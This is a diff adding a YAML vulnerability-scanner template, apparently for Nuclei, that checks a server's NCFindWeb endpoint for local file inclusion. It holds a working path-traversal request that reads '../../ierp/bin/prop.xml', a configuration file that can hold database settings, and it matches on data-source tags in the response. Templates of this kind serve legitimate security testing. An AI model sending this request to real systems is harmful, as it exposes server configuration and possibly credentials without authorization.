@@ -1,0 +1,23 @@
+id: wooyun-path-traversal
+info:
+  name: Wooyun - Local File Inclusion
+  severity: high
+  tags:
+  - lfi
+  - wooyun
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/NCFindWeb?service=IPreAlertConfigService&filename=../../ierp/bin/prop.xml'
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    condition: and
+    words:
+    - <DataSourceClassName>
+    - </DataSourceClassName>
